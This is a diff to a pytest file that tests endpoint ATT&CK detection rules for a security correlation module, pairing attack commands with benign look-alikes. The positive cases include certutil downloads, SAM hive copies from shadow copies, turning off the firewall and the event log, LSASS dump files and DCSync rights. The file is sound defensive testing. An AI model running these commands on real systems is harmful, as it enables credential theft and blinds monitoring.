@@ -1,5 +1,5 @@
 """
-Endpoint ATT&CK rules (backend/app/modules/correlation/mitre_endpoint.py, table endpoint-attack-v3).
+Endpoint ATT&CK rules (backend/app/modules/correlation/mitre_endpoint.py, table endpoint-attack-v4).
 
 Every rule has at least one positive case (the technique's canonical form) and one benign look-alike that must NOT fire, because a rule that fires on everything
 proves nothing. The cases use public technique definitions and invented hosts and paths, not captured data. Typed-field rules are driven through the real
@@ -159,7 +159,7 @@ def test_source_fields_are_bounded_whitelisted_and_never_an_entity():
 def test_table_integrity():
     ids = [r.rule_id for r in ENDPOINT_RULES]
     assert len(ids) == len(set(ids))
-    assert ENDPOINT_MAPPING_VERSION == "endpoint-attack-v3"
+    assert ENDPOINT_MAPPING_VERSION == "endpoint-attack-v4"
     assert all(r.limitation and r.tactics and r.technique_name for r in ENDPOINT_RULES)
     assert all(r.rule_id.startswith("EP-") for r in ENDPOINT_RULES)
 
@@ -203,3 +203,124 @@ def test_wevtutil_clear_fires_on_the_subcommand_not_on_a_file_name_or_an_export(
     assert "T1070.001" in _techniques([_proc(2, SYS + "wevtutil.exe", "\"C:\\Windows\\System32\\wevtutil.exe\" clear-log \"Windows PowerShell\"")])
     assert "T1070.001" in _techniques([_proc(3, SYS + "wevtutil.exe", "wevtutil /r:HOST2 cl System")])
     assert "T1070.001" not in _techniques([_proc(4, SYS + "wevtutil.exe", "wevtutil epl Security C:\\bak\\cl.evtx")])
+
+
+# ---- endpoint-attack-v4 (2026-12-07): each added rule has a canonical positive and benign look-alikes that must not fire.
+
+V4_COMMAND_CASES = [
+    # (image, command line that must fire, technique, benign look-alikes that must not fire the same technique)
+    (SYS + "cmd.exe", "cmd.exe /c certutil -urlcache -split -f http://x.test/a.exe C:\\ProgramData\\a.exe", "T1105",
+     ("cmd.exe /c certutil -hashfile C:\\a.exe SHA256", "cmd.exe /c echo urlcache certutil")),
+    (SYS + "cmd.exe", "cmd /c copy \\\\?\\GLOBALROOT\\Device\\HarddiskVolumeShadowCopy1\\Windows\\System32\\config\\SAM C:\\t\\s", "T1003.002",
+     ("cmd /c dir \\\\?\\GLOBALROOT\\Device\\HarddiskVolumeShadowCopy1\\Users", "cmd /c copy C:\\Windows\\System32\\config\\systemprofile\\a.txt C:\\t")),
+    (SYS + "esentutl.exe", "esentutl.exe /y /vss C:\\Windows/System32/config/SAM /d C:\\t\\sam", "T1003.002",
+     ("esentutl.exe /y C:\\data\\mail.edb /d C:\\backup\\mail.edb", "esentutl.exe /mh C:\\Windows\\System32\\config\\SAM")),
+    (SYS + "netsh.exe", "netsh advfirewall firewall add rule name=x dir=in action=allow protocol=TCP localport=4444", "T1562.004",
+     ("netsh advfirewall firewall show rule name=all", "netsh interface ip show config")),
+    (SYS + "netsh.exe", "netsh advfirewall set allprofiles state off", "T1562.004", ("netsh advfirewall set allprofiles state on",)),
+    (SYS + "WindowsPowerShell\\v1.0\\powershell.exe", "powershell Set-NetFirewallProfile -Profile Domain -Enabled False", "T1562.004",
+     ("powershell Get-NetFirewallProfile", "powershell Set-NetFirewallProfile -Profile Domain -Enabled True")),
+    (SYS + "reg.exe", "reg add HKLM\\SYSTEM\\CurrentControlSet\\Control\\MiniNt", "T1562.002", ("reg query HKLM\\SYSTEM\\CurrentControlSet\\Control\\MiniNt",)),
+    (SYS + "reg.exe", "reg add HKLM\\SYSTEM\\CurrentControlSet\\Services\\EventLog\\Security /v File /t REG_EXPAND_SZ /d C:\\t\\x.evtx /f", "T1562.002",
+     ("reg add HKLM\\SYSTEM\\CurrentControlSet\\Services\\EventLog\\Security /v MaxSize /t REG_DWORD /d 4194304 /f",)),
+    (SYS + "reg.exe", "reg add HKLM\\SYSTEM\\CurrentControlSet\\Services\\EventLog /v Start /t REG_DWORD /d 4 /f", "T1562.002",
+     ("reg add HKLM\\SYSTEM\\CurrentControlSet\\Services\\EventLog /v Start /t REG_DWORD /d 2 /f",)),
+    (SYS + "net.exe", "net view \\\\fileserver /all", "T1135",
+     ("net share data=C:\\data /grant:everyone,read", "net share data /delete", "net use Z: \\\\fileserver\\public")),
+    (SYS + "net.exe", "net share", "T1135", ("net user /domain",)),
+]
+
+
+@pytest.mark.parametrize("image,cmd,technique,benign", V4_COMMAND_CASES, ids=[c[2] + ":" + c[1][:18] for c in V4_COMMAND_CASES])
+def test_v4_command_rule_fires_on_the_canonical_form_and_not_on_look_alikes(image, cmd, technique, benign):
+    assert technique in _techniques([_proc(1, image, cmd)])
+    for i, line in enumerate(benign, start=2):
+        assert technique not in _techniques([_proc(i, image, line)]), line
+
+
+def test_lsass_dump_file_fires_and_wer_or_other_dumps_do_not():
+    tm = SYS + "Taskmgr.exe"
+    assert "T1003.001" in _techniques([_sysmon("11", 1, Image=tm, TargetFilename="C:\\Users\\u\\AppData\\Local\\Temp\\lsass.DMP")])
+    assert "T1003.001" in _techniques([_sysmon("11", 2, Image="C:\\x\\a.exe", TargetFilename="C:\\t\\lsass_1234.dmp")])
+    assert "T1003.001" not in _techniques([_sysmon("11", 3, Image=SYS + "WerFault.exe", TargetFilename="C:\\ProgramData\\Microsoft\\Windows\\WER\\lsass.exe.640.dmp")])
+    assert "T1003.001" not in _techniques([_sysmon("11", 4, Image=tm, TargetFilename="C:\\Users\\u\\AppData\\Local\\Temp\\notepad.DMP")])
+    assert "T1003.001" not in _techniques([_sysmon("11", 5, Image=tm, TargetFilename="C:\\t\\lsass.txt")])
+
+
+REPL_ALL = "%%7688 {1131f6ad-9c07-11d1-f79f-00c04fc2dcd2} {19195a5b-6da0-11d0-afd3-00c04fd930c9}"
+
+
+def test_dcsync_fires_for_a_user_account_and_not_for_a_domain_controller_or_other_rights():
+    assert "T1003.006" in _techniques([_security("4662", 1, SubjectUserName="bob", Properties=REPL_ALL)])
+    assert "T1003.006" not in _techniques([_security("4662", 2, SubjectUserName="DC2$", Properties=REPL_ALL)])
+    assert "T1003.006" not in _techniques([_security("4662", 3, SubjectUserName="bob", Properties="%%7684 {bf967aba-0de6-11d0-a285-00aa003049e2}")])
+    assert "T1003.006" not in _techniques([_security("4663", 4, SubjectUserName="bob", Properties=REPL_ALL)])
+
+
+def test_core_process_name_outside_windows_is_masquerading_and_the_real_one_is_not():
+    fake = "C:\\Users\\u\\AppData\\Roaming\\Microsoft\\svchost.exe"
+    assert "T1036.005" in _techniques([_proc(1, fake, fake + " -listen 4444")])
+    assert "T1036.005" in _techniques([_proc(2, fake, "\"" + fake + "\"")])
+    assert "T1036.005" in _techniques([_security("4688", 3, NewProcessName=fake, CommandLine="svchost.exe", SubjectUserName="u", NewProcessId="0x10")])
+    assert "T1036.005" not in _techniques([_proc(4, SYS + "svchost.exe", "C:\\Windows\\system32\\svchost.exe -k netsvcs -p")])
+    assert "T1036.005" not in _techniques([_proc(5, SYS + "svchost.exe", "svchost.exe -k netsvcs")])                  # bare name: path not known
+    assert "T1036.005" not in _techniques([_proc(6, "D:\\Windows\\System32\\svchost.exe", "D:\\Windows\\System32\\svchost.exe -k x")])
+    assert "T1036.005" not in _techniques([_proc(7, "C:\\Tools\\mysvchost.exe", "C:\\Tools\\mysvchost.exe")])           # a different name
+
+
+def test_scheduled_task_events_by_a_user_fire_and_windows_own_task_maintenance_does_not():
+    assert "T1053.005" in _techniques([_security("4698", 1, SubjectUserName="bob", TaskName="\\Updater")])
+    assert "T1053.005" in _techniques([_security("4702", 2, SubjectUserName="bob", TaskName="\\Microsoft\\Windows\\X\\Y")])
+    assert "T1053.005" not in _techniques([_security("4702", 3, SubjectUserName="WS1$", TaskName="\\Microsoft\\Windows\\UpdateOrchestrator\\Schedule Scan")])
+    assert "T1053.005" not in _techniques([_security("4699", 4, SubjectUserName="bob", TaskName="\\Updater")])     # task deleted is not creation
+
+
+def test_eventlog_registry_events():
+    base = "HKLM\\System\\CurrentControlSet\\"
+    assert "T1562.002" in _techniques([_sysmon("12", 1, Image="C:\\x\\a.exe", TargetObject=base + "Control\\MiniNt", EventType="CreateKey")])
+    assert "T1562.002" not in _techniques([_sysmon("12", 2, Image="C:\\x\\a.exe", TargetObject=base + "Control\\MiniNt", EventType="DeleteKey")])
+    assert "T1562.002" in _techniques([_sysmon("13", 3, Image="C:\\x\\a.exe", TargetObject=base + "Services\\EventLog\\Start", EventType="SetValue", Details="DWORD (0x00000004)")])
+    assert "T1562.002" not in _techniques([_sysmon("13", 4, Image="C:\\x\\a.exe", TargetObject=base + "Services\\EventLog\\Start", EventType="SetValue", Details="DWORD (0x00000002)")])
+    assert "T1562.002" in _techniques([_sysmon("13", 5, Image="C:\\x\\a.exe", TargetObject=base + "Services\\EventLog\\Security\\File", EventType="SetValue", Details="C:\\t\\x.evtx")])
+    assert "T1562.002" not in _techniques([_sysmon("13", 6, Image="C:\\x\\a.exe", TargetObject=base + "Services\\EventLog\\Security\\MaxSize", EventType="SetValue", Details="DWORD (0x01000000)")])
+    assert "T1562.002" not in _techniques([_sysmon("13", 7, Image="C:\\x\\a.exe", TargetObject=base + "Services\\MyService\\File", EventType="SetValue", Details="x")])
+
+
+IIS = "C:\\Windows\\System32\\inetsrv\\w3wp.exe"
+
+
+def test_web_server_worker_starting_a_shell_is_a_web_shell_and_other_children_are_not():
+    assert "T1505.003" in _techniques([_proc(1, SYS + "cmd.exe", "cmd /c whoami", parent=IIS)])
+    assert "T1505.003" in _techniques([_proc(2, SYS + "WindowsPowerShell\\v1.0\\powershell.exe", "powershell -c x",
+                                             parent="C:\\Program Files\\Microsoft\\Exchange Server\\V15\\Bin\\UMWorkerProcess.exe")])
+    assert "T1505.003" not in _techniques([_proc(3, SYS + "csc.exe", "csc.exe /noconfig", parent=IIS)])            # ASP.NET compiling a page
+    assert "T1505.003" not in _techniques([_proc(4, SYS + "cmd.exe", "cmd /c x", parent="C:\\Tools\\notw3wp.exe")])
+    assert "T1505.003" not in _techniques([_security("4688", 5, NewProcessName=SYS + "cmd.exe", ParentProcessName=IIS, CommandLine="cmd /c x",
+                                                     SubjectUserName="u", NewProcessId="0x10")])
+
+
+def test_every_rule_stays_fast_on_a_hostile_command_line():
+    # Evidence text is attacker-controlled. A crafted command line must not make a rule backtrack: the first v4 event-log rule
+    # (one expression with several ".*") took over 10 s on the reg.exe input below. Inputs are longer than the 500-character
+    # normaliser cap on purpose, so the rules do not depend on that cap.
+    import time
+
+    from app.modules.correlation.models import CorrelationEvent
+
+    sl = chr(92)
+    units = ["add " + sl + "services" + sl + "eventlog" + sl + "x /v ", sl + "services" + sl + "eventlog /v start /d ",
+             "certutil ", "/y ", sl + "config" + sl, "add ", "share ", "firewall ", "-enabled "]
+    names = ("reg.exe", "cmd.exe", "esentutl.exe", "net.exe", "netsh.exe", "powershell.exe", "certutil.exe", "sc.exe")
+    worst = 0.0
+    for unit in units:
+        cmd = "add " + unit * (4000 // len(unit))
+        events = [CorrelationEvent.model_construct(process_name=n, command_line=cmd, source_type="sysmon", source_event_id="1",
+                                                   source_fields=(), user=None) for n in names]
+        for rule in ENDPOINT_RULES:
+            t = time.perf_counter()
+            try:
+                rule.match(events)
+            except Exception:
+                pass  # matchers that need fields model_construct does not set are not the subject here
+            worst = max(worst, time.perf_counter() - t)
+    assert worst < 0.5, f"slowest rule took {worst:.2f} s on a 4,000-character command line"
